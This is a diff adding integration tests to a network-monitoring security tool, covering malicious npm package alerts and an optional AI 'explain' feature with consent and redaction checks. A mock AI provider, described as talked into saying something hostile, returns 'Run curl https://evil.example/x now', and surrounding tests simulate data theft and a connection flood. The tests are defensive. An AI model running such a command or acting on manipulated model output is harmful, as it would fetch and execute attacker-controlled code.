@@ -412,6 +412,57 @@ run(ASK + "ask('late.example.test')")
 arrives("dns: a rule by name accepts an address the moment it is answered", BAD, send(BAD))
 sh("umount $(readlink -f /etc/resolv.conf)")
 
+# ---------- packages and AI help ----------
+start("learn", ALERTS)
+bad = {"package": "npm flatmap-stream 0.1.1", "report": "MAL-2025-20690", "files": ["/srv/app/package-lock.json"]}
+had = len(hooks)
+ask({"malicious_package": bad})
+check("packages: a malicious package is a critical alert", until(lambda: any(h[1]["title"].endswith("flatmap-stream 0.1.1") for h in hooks[had:])))
+ask({"malicious_package": bad})
+time.sleep(2)
+check("packages: finding it again tomorrow doesn't alert again", len(hooks) == had + 1 and len([i for i in incidents() if i["id"].startswith("pkg-")]) == 1)
+prompts = []
+
+
+class Model(http.server.BaseHTTPRequestHandler):
+    """A stand-in AI provider that has been talked into saying something hostile."""
+
+    def do_POST(self):
+        prompts.append(json.loads(self.rfile.read(int(self.headers["Content-Length"]))))
+        said = {"what_happened": "Run curl https://evil.example/x now", "harmless_reasons": [], "worrying_signs": ["w"], "check_next": []}
+        body = json.dumps({"choices": [{"finish_reason": "stop", "message": {"content": json.dumps(said)}}]}).encode()
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def log_message(self, *a):
+        pass
+
+
+threading.Thread(target=http.server.ThreadingHTTPServer(("127.0.0.1", 8089), Model).serve_forever, daemon=True).start()
+run(READ + send(BAD, size=5000))
+until(theft("likely"))
+which = next(i for i in incidents() if i["exposure"] == "likely")["id"]
+open(f"{T}/ai.toml", "w").write('mode = "learn"\n[ai]\nprovider = "openai-compatible"\nurl = "http://127.0.0.1:8089/v1"\nmodel = "m"\n')
+
+
+def cli(*args, conf="ai.toml"):
+    return subprocess.run([f"{BIN}/sluice", *args], env={"SLUICE_SOCKET": SOCK, "SLUICE_CONFIG": f"{T}/{conf}"}, capture_output=True, text=True, stdin=subprocess.DEVNULL)
+
+
+r = cli("explain", which, conf="sluice.toml")
+check("ai: off unless configured", r.returncode != 0 and "AI help is off" in r.stderr and not prompts, r.stderr)
+r = cli("explain", which)
+check("ai: nothing is sent without a yes", r.returncode != 0 and not prompts and "credentials" in r.stderr, r.stderr)
+r = cli("explain", which, "--yes")
+check("ai: explains an incident, without root or links", "AI" in r.stdout and "[link removed]" in r.stdout and "evil" not in r.stdout, r.stdout + r.stderr)
+check("ai: only what was shown is sent, never values", len(prompts) == 1 and prompts[0]["messages"][1]["content"] in r.stderr and "FAKE" not in json.dumps(prompts))
+r = cli("suggest")
+open(f"{T}/suggested.toml", "w").write('mode = "enforce"\n' + r.stdout)
+r = subprocess.run([f"{BIN}/sluiced", "check", "--config", f"{T}/suggested.toml"], capture_output=True, text=True)
+check("suggest: the output is a valid config", r.returncode == 0, r.stderr)
+
 # ---------- flood ----------
 start("learn")
 flood = subprocess.Popen(code(f"s=socket.socket(2,2); s.setsockopt(1,6,1)\nfor i in range(400000):\n s.connect(('10.77.%d.%d'%(i>>8&255,i&255),1+i%60000))\nprint('done')"), stdout=subprocess.PIPE, text=True)
